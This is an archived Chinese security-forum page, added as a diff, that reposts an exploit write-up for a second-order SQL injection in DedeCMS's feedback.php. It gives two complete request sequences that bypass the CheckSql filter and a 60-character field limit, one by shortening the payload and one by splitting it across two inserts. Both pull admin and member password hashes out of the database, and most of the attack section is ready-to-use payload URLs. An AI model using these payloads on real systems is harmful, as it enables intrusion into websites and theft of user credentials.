@@ -1,0 +1,350 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>关于冰封的《DEDECMS 通杀鸡肋注入一枚》利用exp 原60字符限制突破利用</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>关于冰封的《DEDECMS 通杀鸡肋注入一枚》利用exp 原60字符限制突破利用</h1>
+
+<div class="meta">
+
+作者：anlfi
+
+<br>
+
+发布时间：2013-05-17 10:29:23
+
+<br>
+
+浏览：5918
+
+&nbsp;&nbsp;
+
+评论：21
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">关于冰封的《DEDECMS 通杀鸡肋注入一枚》利用exp 原60字符限制突破利用</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-17 10:29:23</span>
+<span class="meta_comments"><a href="articles-22876.html#comments">21</a></span>
+                        <span class="meta_author"><a href="members-profile-5520.html" title="anlfi" rel="author" class="article-meta-data"><i class="fa fa-user"></i>anlfi</a></span>
+                        <span class="meta_eyes">5918</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+我这里就直接复制了╮(╯▽╰)╭sorry<br>
+<br>
+Dedecms 二次注入经典exp构造 原60字符限制突破利用<br>
+发表回复<br>
+0×01 前言<br>
+<br>
+作者：Tycx2ry@SafeKey Team<br>
+<br>
+Long long ago,<a href="/cdn-cgi/l/email-protection#2a53536a594b4c4f414f534f5804494547"><span class="__cf_email__" data-cfemail="730a0a330012151618160a16015d101c1e">[email&nbsp;protected]</span></a>发现dedecms二次注入的一个经典代码审计中二次攻击的案例，但限于字段大小不能超过60字节而显得比较鸡肋，在safekeyer集体的智慧之下发现两种突破办法。<br>
+<br>
+此文重在exp的构造，如需详细漏洞分析，请看：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-018562" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-018562</a>（<a href="https://www.t00ls.com/thread-22246-1-2.html" target="_blank">https://www.t00ls.com/thread-22246-1-2.html</a>）<br>
+<br>
+0×02 方法一：直接缩短法<br>
+<br>
+理论：insert –&gt; select –&gt;insert –&gt;select<br>
+<br>
+Exp:（红色表示重点数据）<br>
+<br>
+第一次insert<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fdede%2Fplus%2Ffeedback.php" target="_blank">http://127.0.0.1/dede/plus/feedback.php</a><br>
+<br>
+?action=send<br>
+<br>
+&amp;comtype=comments<br>
+<br>
+&amp;aid=1<br>
+<br>
+&amp;isconfirm=yes<br>
+<br>
+&amp;cmtuser=admin<br>
+<br>
+&amp;msg=asfsafsdaf<br>
+<br>
+&amp;face=6<br>
+<br>
+&amp;validate=slep<br>
+<br>
+&amp;title=1′,”‘”,1,3,4,5,6,7,8,(select pwd from %23@__admin))%23<br>
+<br>
+&amp;sbbt=%E5%8F%91%E9%80%81%E8%AF%84%E8%AE%BA<br>
+<br>
+第二次insert<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fdede%2Fplus%2Ffeedback.php" target="_blank">http://127.0.0.1/dede/plus/feedback.php</a><br>
+<br>
+?action=send<br>
+<br>
+&amp;comtype=reply<br>
+<br>
+&amp;fid=27<br>
+<br>
+&amp;isconfirm=yes<br>
+<br>
+&amp;cmtuser=admin<br>
+<br>
+&amp;msg=asfsafsdaf<br>
+<br>
+&amp;face=6<br>
+<br>
+&amp;validate=angr<br>
+<br>
+&amp;title=1<br>
+<br>
+&amp;sbbt=%E5%8F%91%E9%80%81%E8%AF%84%E8%AE%BA<br>
+<br>
+看出我们第一次insert的payload是：<br>
+<br>
+1′,”‘”,1,3,4,5,6,7,8,(select pwd from %23@__admin))%23<br>
+<br>
+数据库：<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+返回结果：<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+绕过具体代码分析：<div id="code0"><pre><code class="php">function CheckSql($db_string,$querytype='select')<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;·····（此处省略）<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while (TRUE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$pos = strpos($db_string, '\'', $pos + 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($pos === FALSE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$clean .= substr($db_string, $old_pos, $pos - $old_pos);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;while (TRUE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pos1 = strpos($db_string, '\'', $pos + 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pos2 = strpos($db_string, '\\', $pos + 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ($pos1 === FALSE)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; elseif ($pos2 == FALSE || $pos2 &gt; $pos1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$pos = $pos1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pos = $pos2 + 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$clean .= '$s$';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$old_pos = $pos + 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$clean .= substr($db_string, $old_pos);<br>
+//echo $clean;exit();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$clean = trim(strtolower(preg_replace(array('~\s+~s' ), array(' '), $clean)));<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;····（此处省略）&nbsp; &nbsp; <br>
+}<br>
+ </code></pre></div>上述检测代码作用就是替换sql语句中两个引号之间的内容为$s$<br>
+<br>
+第二次insert的sql:<br>
+<br>
+INSERT INTO<br>
+<br>
+`#@__feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`,`mid`,`bad`,`good`,`ftype`,`face`,`msg`)<br>
+<br>
+VALUES (’1′,’0′,’test’,’1′,”‘”,1,3,4,5,6,7,8,(select pwd from dede_admin))#’,’127.0.0.1′,’1′,’1367583435′,’2′,’0′,’0′,’feedback’,’6′,’asfsafsdaf’)<br>
+<br>
+经过上述处理：<br>
+<br>
+INSERT INTO<br>
+<br>
+`dede_feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`,`mid`,`bad`,`good`,`ftype`,`face`,`msg`)<br>
+<br>
+VALUES ($s$,$s$,$s$,$s$,”$s$,$s$,$s$,$s$,$s$,$s$,$s$,$s$,$s$,$s$)<br>
+<br>
+然后function CheckSql($db_string,$querytype=’select’)得检测绕过了。<br>
+<br>
+重点在关于单引号的处理，用双引号引上单引号，使单引号作为字符串，单引号在绕过注入检测起了重要作用，又使之在完整的insert不能发挥单引号作用，只作为字符串。<br>
+<br>
+ <br>
+<br>
+0×03 方法二：两次插入结合法<br>
+<br>
+理论：insert –&gt; select –&gt;insert –&gt;select<br>
+<br>
+Exp:（红色表示重点数据）<br>
+<br>
+第一次insert<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fdede%2Fplus%2Ffeedback.php" target="_blank">http://127.0.0.1/dede/plus/feedback.php</a><br>
+<br>
+?action=send<br>
+<br>
+&amp;comtype=comments<br>
+<br>
+&amp;aid=1<br>
+<br>
+&amp;isconfirm=yes<br>
+<br>
+&amp;cmtuser=admin<br>
+<br>
+&amp;msg=asfsafsdaf<br>
+<br>
+&amp;face=6<br>
+<br>
+&amp;validate=slep<br>
+<br>
+&amp;title=1′,(char(@`’`)),/*<br>
+<br>
+&amp;sbbt=%E5%8F%91%E9%80%81%E8%AF%84%E8%AE%BA<br>
+<br>
+第二次insert<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fdede%2Fplus%2Ffeedback.php" target="_blank">http://127.0.0.1/dede/plus/feedback.php</a><br>
+<br>
+?aid=1<br>
+<br>
+&amp;action=send<br>
+<br>
+&amp;comtype=reply<br>
+<br>
+&amp;fid=48<br>
+<br>
+&amp;isconfirm=yes<br>
+<br>
+&amp;validate=craf<br>
+<br>
+&amp;msg=*/1,2,3,4,5,6,7,(select/**/concat(userid,0x3a,pwd)/**/from/**/dede_member/**/limit/**/1))%23<br>
+<br>
+通过两次insert向数据库中插入payload的不同部分，然后组合起来成为一个完整的payload<br>
+<br>
+第一次插入：1′,(char(@`’`)),/*<br>
+<br>
+第二次插入：*/1,2,3,4,5,6,7,(select/**/concat(userid,0x3a,pwd)/**/from/**/dede_member/**/limit/**/1))%23<br>
+<br>
+组成最后完整的语句：<br>
+<br>
+INSERT INTO<br>
+<br>
+`#@__feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`,`mid`,`bad`,`good`,`ftype`,`face`,`msg`)<br>
+<br>
+VALUES (’1′,’0′,’test’,’1′,(char(@`’`)),/*’,’127.0.0.1′,’1′,’1367591176′,’2′,’0′,’0′,’feedback’,’0′,’@`\’`*/,2,3,4,5,6,7,8,(selectconcat(userid,0x7c,pwd)from#@__admin))’)<br>
+<br>
+经过防注入函数处理：<br>
+<br>
+insert into `dede_feedback`(`aid`,`typeid`,`username`,`arctitle`,`ip`,`ischeck`,`dtime`,`mid`,`bad`,`good`,`ftype`,`face`,`msg`) values ($s$,$s$,$s$,$s$,(char(@`$s$,$s$,$s$,$s$,$s$,$s$,$s$,$s$,$s$,$s$)<br>
+<br>
+完全没有问题绕过。<br>
+<br>
+数据库：<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+返回结果：<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+<br>
+时间是5月5号 看过的就算了 不过论坛上没有 今天早上无意间看到的就发上来了</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/55/20_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5520.html"><span>anlfi</span></a><span class="posts">56篇文章</span><span class="posts">3702篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
